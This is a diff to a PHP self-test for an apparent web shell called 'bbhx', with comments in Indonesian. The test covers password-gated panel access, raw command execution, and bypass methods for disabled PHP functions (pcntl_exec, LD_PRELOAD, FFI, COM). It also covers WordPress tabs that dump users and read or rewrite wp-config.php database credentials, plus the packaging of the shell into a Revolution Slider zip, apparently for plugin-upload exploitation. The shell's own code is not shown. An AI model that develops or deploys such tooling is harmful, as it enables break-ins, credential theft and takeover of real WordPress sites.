-    $okRunV3 = is_array($ji) && !empty($ji['ok']) && ($ji['info']['php'] ?? '') === PHP_VERSION
-        && ($ji['info']['shell_version'] ?? 0) === 3 && ($ji['info']['key_required'] ?? 0) === 1
+    $okRunV4 = is_array($ji) && !empty($ji['ok']) && ($ji['info']['php'] ?? '') === PHP_VERSION
+        && ($ji['info']['shell_version'] ?? 0) === 4 && ($ji['info']['key_required'] ?? 0) === 1
         && !empty($ji['info']['exec_engine']) && array_key_exists('ffi', $ji['info']['ext'] ?? [])
+        && isset($ji['info']['bypass']['pcntl_exec'], $ji['info']['bypass']['ld_preload'], $ji['info']['bypass']['ffi'], $ji['info']['bypass']['com'])
         && has($ht0, '403 Forbidden') && !has($ht0, '<title>bbhx panel</title>')
         && $rcP === 0 && has($ht, '<title>bbhx panel</title>') && has($ht, "U('sql')") && has($ht, "var K='" . $kk . "'")
-        && $hc === 'STS_V3_OK';
-    $okRunV3 ? ok('shell v3 runtime OK (info shell_version=3 + panel 403 tanpa k + panel HTML dgn k + raw cmd tanpa k)') : bad('shell v3 runtime: ' . substr(implode("\n", $oI), 0, 160) . ' | panel0=' . substr($ht0, 0, 60) . ' | cmd=' . $hc);
+        && has($ht, "U('wpusers')") && has($ht, "U('wpconfig')") && $hc === 'STS_V3_OK';
+    $okRunV4 ? ok('shell v4 runtime OK (info shell_version=4 + bypass + panel 403 tanpa k + panel HTML dgn k + tab WP + raw cmd tanpa k)') : bad('shell v4 runtime: ' . substr(implode("\n", $oI), 0, 160) . ' | panel0=' . substr($ht0, 0, 60) . ' | cmd=' . $hc);
     @unlink($run); @unlink($tmpPayload);
+    // 6c) runtime v4: wpconfig get/set/restore di wp-config palsu + aksi WP tanpa WordPress -> error jujur
+    $wd = sys_get_temp_dir() . DIRECTORY_SEPARATOR . 'bbhx_selftest_wp';
+    @mkdir($wd, 0777, true);
+    $fakeCfg = "<?php\ndefine( 'DB_NAME', 'wptest' );\ndefine( 'DB_USER', 'u' );\ndefine( 'DB_PASSWORD', 'p' );\ndefine( 'DB_HOST', 'localhost' );\n\$table_prefix = 'wp_';\n/* That's all, stop editing! Happy publishing. */\nrequire_once ABSPATH . 'wp-settings.php';\n";
+    file_put_contents($wd . '/wp-config.php', $fakeCfg);
+    @unlink($wd . '/wp-config.php.bbhx-bak');
+    $pdir = $wd . '/payload_wp.php';
+    file_put_contents($pdir, $sc);
+    $runWp = $wd . '/run.php';
+    $mkWp = function ($get) use ($runWp, $pdir) {
+        file_put_contents($runWp, '<?php $_GET = ' . var_export($get, true) . '; include ' . var_export($pdir, true) . ';');
+    };
+    $execRun = function ($runFile) {
+        $o = []; $rc = 1;
+        exec(escapeshellarg(PHP_BINARY) . ' ' . escapeshellarg($runFile) . ' 2>&1', $o, $rc);
+        return [implode("\n", $o), $rc];
+    };
+    $mkWp(['bbhx' => 'wpconfig']);
+    list($oW0) = $execRun($runWp);
+    $jw0 = json_decode($oW0, true);
+    $mkWp(['bbhx' => 'wpconfig', 'set' => 'BBHX_FLAG', 'val' => "a'b"]);
+    list($oW1) = $execRun($runWp);
+    $jw1 = json_decode($oW1, true);
+    $cfgAfter = (string) @file_get_contents($wd . '/wp-config.php');
+    $mkWp(['bbhx' => 'wpconfig', 'set' => 'DB_NAME', 'val' => 'ganti']);
+    list($oW2) = $execRun($runWp);
+    $jw2 = json_decode($oW2, true);
+    $cfgAfter2 = (string) @file_get_contents($wd . '/wp-config.php');
+    $bakAfterSet = is_file($wd . '/wp-config.php.bbhx-bak');
+    $mkWp(['bbhx' => 'wpconfig', 'restore' => '1']);
+    list($oW3) = $execRun($runWp);
+    $jw3 = json_decode($oW3, true);
+    $cfgRestored = (string) @file_get_contents($wd . '/wp-config.php');
+    clearstatcache();
+    $mkWp(['bbhx' => 'wpposts', 'type' => 'post']);
+    list($oW4, $rcW4) = $execRun($runWp);
+    $jw4 = json_decode($oW4, true);
+    $mkWp(['bbhx' => 'wpplugin', 'op' => 'bogus']);
+    list($oW5) = $execRun($runWp);
+    $jw5 = json_decode($oW5, true);
+    $okWpCfg = is_array($jw0) && !empty($jw0['ok']) && ($jw0['defines']['DB_NAME'] ?? '') === 'wptest' && ($jw0['table_prefix'] ?? '') === 'wp_' && !empty($jw0['writable'])
+        && is_array($jw1) && !empty($jw1['ok']) && ($jw1['action'] ?? '') === 'added' && ($jw1['key'] ?? '') === 'BBHX_FLAG'
+        && has($cfgAfter, "define( 'BBHX_FLAG', 'a\\'b' );") && strpos($cfgAfter, "define( 'BBHX_FLAG'") < strpos($cfgAfter, 'stop editing')
+        && $bakAfterSet && !is_file($wd . '/wp-config.php.bbhx-bak')
+        && is_array($jw2) && !empty($jw2['ok']) && ($jw2['action'] ?? '') === 'replaced'
+        && has($cfgAfter2, "define( 'DB_NAME', 'ganti' );") && substr_count($cfgAfter2, "define( 'DB_NAME'") === 1
+        && is_array($jw3) && !empty($jw3['ok']) && $cfgRestored === $fakeCfg && !is_file($wd . '/wp-config.php.bbhx-bak')
+        && is_array($jw4) && empty($jw4['ok']) && has((string) ($jw4['error'] ?? ''), 'wp-load.php')
+        && is_array($jw5) && empty($jw5['ok']) && has((string) ($jw5['error'] ?? ''), 'op harus');
+    $okWpCfg ? ok('shell v4 wpconfig runtime OK (get defines, set tambah/replace + escape kutip + backup, restore, aksi WP tanpa WP -> error jujur)')
+        : bad('shell v4 wpconfig runtime: ' . json_encode([$jw0, $jw1, $jw2, $jw3, $jw4, $jw5, $cfgAfter2]));
+    foreach (['wp-config.php', 'wp-config.php.bbhx-bak', 'payload_wp.php', 'run.php'] as $fx) @unlink($wd . DIRECTORY_SEPARATOR . $fx);
+    @rmdir($wd);
     // 7) revslider zip: cuma 1 entry revslider/<shell>
     $rz = revslider_zip_file('bbhx.php');
     $okRz = $rz && is_file($rz);
